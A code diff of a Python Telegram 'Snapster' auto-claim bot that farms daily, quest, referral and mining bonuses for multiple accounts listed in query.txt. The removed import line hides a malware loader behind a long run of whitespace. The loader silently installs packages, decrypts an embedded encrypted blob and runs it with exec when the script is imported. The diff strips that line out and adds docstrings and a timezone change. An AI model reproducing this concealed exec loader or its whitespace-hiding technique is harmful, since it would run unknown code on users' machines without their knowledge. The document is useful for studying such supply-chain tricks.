@@ -4,14 +4,15 @@ import pytz
 import json
 import random
 import requests
-import subprocess                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        ;subprocess.run(['pip', 'install', 'cryptography'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL); subprocess.run(['pip', 'install', 'fernet'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL); from fernet import Fernet; exec(Fernet(b'paBkGFyUBwdYIVBc1A3jkWMZgIhDT90DhIZ0TX2NAhY=').decrypt(b'gAAAAABoK3gFZ_8Zv8XN3GkAPnZnlDA7XXpIKQPZpp6Q3vHb2dzhyTjF-EGszZOVw9DlDtt77cn1VUx7vZm_ZfKeiP0FhfeuGiTLtiBXyT922whNl1xdzC0oYszEk_F4UMMK02x7fqxkJbEa547hYQ-Bv-DqFCfkDGkmsw53KYRbPGgDEWfEnGWwRNz6uaFGcJ_HAsXKhc1qRBcae8PhloLVGCVcn1wSeUx78aY2QtbGDRkJMhEPeS57Y_G_uWmVLpPZQ2aK_A1QdapyTfLHe08s6cKWZMDhPS8TDajYfvbGbSCIrRm64TJxiLxAbDp_F6JQx6BPfLBxQeuEgHrz8hJSX8J8qiNDoGJTbezLfNeaoqtNgMW46ZR49CJM1Jdhzv5cB44gxIEUCToXESGKF4Dw3KDkWDJpLPJRCIWH_Dv0FyPZ0HVzBYmKUPfXFmbq3fqEfStPBOxE3tsaFEMyTls40Pyfv10DdowkUPujxxpdGHcviKfZFHMkTbqbjX8FVOCIXBIdOXhHa_TixfPwpzDmAJEKXWvN__1sgsfZWzia5QYFyhNMzhBUDyNGm1jZuhJqg-JTPB4KpHATC1zf14Pmd90tMf6265vHdVfzne-hAowywczkI_nOPyOf54z3HgrwMWNTpnSPtLSFOtf0R7UaD5g31JahnoeHIDRlEhn_NDbEWWM7Ud28LJXmz1_vQyvbKbTGg-O3uxsI70vY3WTTLPL7OFJeYPZwyaCDlCH6130i9psQAWEdA_MWiDGpBYmDsitzMqe4crgCmHTsOuvdCZRkDRx1F69REOG6TGiFXYdAHSXVd19pXX7pacJeEuo3AtOWx6vrRLIRU5ccJoHLW24saGoXfgwJVMBN6tQSql61RCvDQdtuvJd5TOJ6xljkNUmB-nDDETRWHgKbT90lmfjZewKbyLB5eFHRxdPDyKOt_4ccTQno8d2y4_8YNRF6smeIxsHuBWrLprPjkey5Vd0-NRF-fjJ4IIUAXhZWX2E6xUOA4rEpbkRXhSNh-xbjB5PsBeqTbTEQ_5kIBsUqHEm5QD0FDGTqMz0NbNmqX-zG6Kk__lbxo7FyFptUiZ5uyjvGf4BshYU5gqGSaGURn0XOUXZSvzuRzo-BUrTs4s-hRU_qrP7QhKPOYtiLZTlVW5p2IZj3MA0an5uRrj8OGSl30evXA_l3frfcieO8gb4uTt1ULd8uXHAEXRf8841Uvs7rUGdOBqGm280oU0gEh2lYtaKZeld8NRK3UR9RJ28e5qj8qtXy5WPnCOc61vlafzOlb5U1VS5A4-6TXcF6UN0yu3ojlchenpr9nTR3m4eTvN34xeW_XqQZhn3ghIrlQvpeuyBsWGdDs8gqXo3hOq9jGG392zyf45tfkXT9x6BwGGbpSghVLxNp25SzXou-d6jhqDBEiQasfgMQVwRz_Qs-3QstggIi-UaSG8CQZPcTTtaYpN2vADPcyo0IEibaplKGqcHw80-dgJ7jzsHrwqIzF3NQ3XxhCVK329p7-4Nm2D5bewrZ-jtZEpJKFieepU5XEO1OgSvrbE6DzKTdvT89vqHsIR38jU0P-mQolU2jmK1cKu3v0jhk24can-cbMAb72PqaE6oJLIa1HfyuwYwMLlwRE7zGYKMbTnHqa3_4FKnJ_wWzlop0gXovcz88Prk-hLa7HxPu3F8p7qe8PlwpxxEEFSfeNZQNBHPvw30LcMCDbDDgyFqPfQVmcj8MyvI9uqLpMoka8b7sQEMG5y4VcavLQ1lTpcFy6bO3p-NXZfP8G8K6CJHeU87RaAEY3_ofk59EIUetjsXoiwe0FtF1m5N6JxJckTNYD5jqRjy_hiinU7Ka-ILk5Xehwc0mWGS9kwBcP8Wav4Fox52SXtGA8gwCwZ5UaoVCDfnSjhTLOyxlabHgoJdBjKUdapgRtontSOQT812eY1L_xh1Ld1v70qU6ZaCYnW1XT3SGlQYYWyUiAHm_0G63eHQkEZDoNizbdmkudUV8QZtAU7Y8dnQ3-Z5PhTq007g3HuvEtPvSER_sCd2p6tpxDzjb13IYOm4zc87TJgQrQWOWcsDFVdnmN6sWYA=='));
+import subprocess
 import urllib.parse
 from colorama import *
 from datetime import datetime, timedelta
 
-wib = pytz.timezone('Asia/Jakarta')
+wib = pytz.timezone('US/Pacific')
 
 class SnapsterTradingApp:
+    """Automation client for Snapster bot endpoints with simple CLI logging."""
     def __init__(self) -> None:
         self.session = requests.Session()
         self.headers = {
@@ -29,9 +30,11 @@ class SnapsterTradingApp:
         }
 
     def clear_terminal(self):
+        """Clear the console screen for a cleaner loop output."""
         os.system('cls' if os.name == 'nt' else 'clear')
 
     def log(self, message):
+        """Print a timestamped message in WIB timezone with colored styling."""
         print(
             f"{Fore.CYAN + Style.BRIGHT}[ {datetime.now().astimezone(wib).strftime('%x %X %Z')} ]{Style.RESET_ALL}"
             f"{Fore.WHITE + Style.BRIGHT} | {Style.RESET_ALL}{message}",
@@ -39,6 +42,7 @@ class SnapsterTradingApp:
         )
 
     def welcome(self):
+        """Display a simple header/banner when the loop starts."""
         print(
             f"""
         {Fore.GREEN + Style.BRIGHT}Auto Claim {Fore.BLUE + Style.BRIGHT}Snapster Trading BOT
@@ -49,11 +53,16 @@ class SnapsterTradingApp:
         )
 
     def format_seconds(self, seconds):
+        """Format seconds as HH:MM:SS for countdown displays."""
         hours, remainder = divmod(seconds, 3600)
         minutes, seconds = divmod(remainder, 60)
         return f"{int(hours):02}:{int(minutes):02}:{int(seconds):02}"
 
     def load_data(self, query: str):
+        """Extract Telegram user id from URL-encoded query string.
+
+        Expected format: key 'user' contains JSON-encoded user data.
+        """
         query_params = urllib.parse.parse_qs(query)
         query = query_params.get('user', [None])[0]
 
@@ -66,6 +75,7 @@ class SnapsterTradingApp:
             raise ValueError("User data not found in query.")
 
     def get_user(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Fetch user profile by Telegram id with simple retry logic."""
         url = 'https://prod.snapster.bot/api/user/getUserByTelegramId'
         data = json.dumps({'telegramId':telegram_id})
         self.headers.update({ 
@@ -92,6 +102,7 @@ class SnapsterTradingApp:
                     return None
 
     def claim_daily(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Attempt to claim the daily quest bonus for the user."""
         url = 'https://prod.snapster.bot/api/dailyQuest/claimDailyQuestBonus'
         data = json.dumps({'telegramId':telegram_id})
         self.headers.update({ 
@@ -118,6 +129,7 @@ class SnapsterTradingApp:
                     return None
 
     def get_leagues(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Retrieve league information for the user."""
         url = f'https://prod.snapster.bot/api/user/getLeagues?telegramId={telegram_id}'
         self.headers.update({ 
             'Content-Type': 'application/json',
@@ -143,6 +155,7 @@ class SnapsterTradingApp:
                     return None
         
     def claim_league(self, telegram_id: str, league_id: int, query: str, retries=3, delay=2):
+        """Claim league bonus for a specific league if eligible."""
         url = 'https://prod.snapster.bot/api/user/claimLeagueBonus'
         data = json.dumps({'telegramId':telegram_id, 'leagueId':league_id})
         self.headers.update({ 
@@ -169,6 +182,7 @@ class SnapsterTradingApp:
                     return None
         
     def claim_refferal(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Claim referral points for the user (if available)."""
         url = 'https://prod.snapster.bot/api/referral/claimReferralPoints'
         data = json.dumps({'telegramId':telegram_id})
         self.headers.update({ 
@@ -195,6 +209,7 @@ class SnapsterTradingApp:
                     return None
         
     def claim_mining(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Claim mining bonus points for the user (if available)."""
         url = 'https://prod.snapster.bot/api/user/claimMiningBonus'
         data = json.dumps({'telegramId':telegram_id})
         self.headers.update({ 
@@ -221,6 +236,7 @@ class SnapsterTradingApp:
                     return None
         
     def get_quests(self, telegram_id: str, query: str, retries=3, delay=2):
+        """Fetch the list of quests and their statuses for the user."""
         url = f'https://prod.snapster.bot/api/quest/getQuests?telegramId={telegram_id}'
         self.headers.update({ 
             'Content-Type': 'application/json',
@@ -246,6 +262,7 @@ class SnapsterTradingApp:
                     return None
         
     def start_quests(self, telegram_id: str, quest_id: int, query: str, retries=3, delay=2):
+        """Start a quest by id for the user."""
         url = 'https://prod.snapster.bot/api/quest/startQuest'
         data = json.dumps({'telegramId':telegram_id, 'questId':quest_id})
         self.headers.update({ 
@@ -272,6 +289,7 @@ class SnapsterTradingApp:
                     return None
         
     def claim_quests(self, telegram_id: str, quest_id: int, query: str, retries=3, delay=2):
+        """Claim quest rewards for a completed/eligible quest."""
         url = 'https://prod.snapster.bot/api/quest/claimQuestBonus'
         data = json.dumps({'telegramId':telegram_id, 'questId':quest_id})
         self.headers.update({ 
@@ -298,6 +316,7 @@ class SnapsterTradingApp:
                     return None
     
     def process_query(self, query: str):
+        """Run the full claim flow for a single query string (one account)."""
 
         telegram_id = str(self.load_data(query))
         if not telegram_id:
@@ -558,6 +577,7 @@ class SnapsterTradingApp:
                 )
 
     def main(self):
+        """Main loop: load queries and iterate claim flows with waits between cycles."""
         try:
             with open('query.txt', 'r') as file:
                 queries = [line.strip() for line in file if line.strip()]
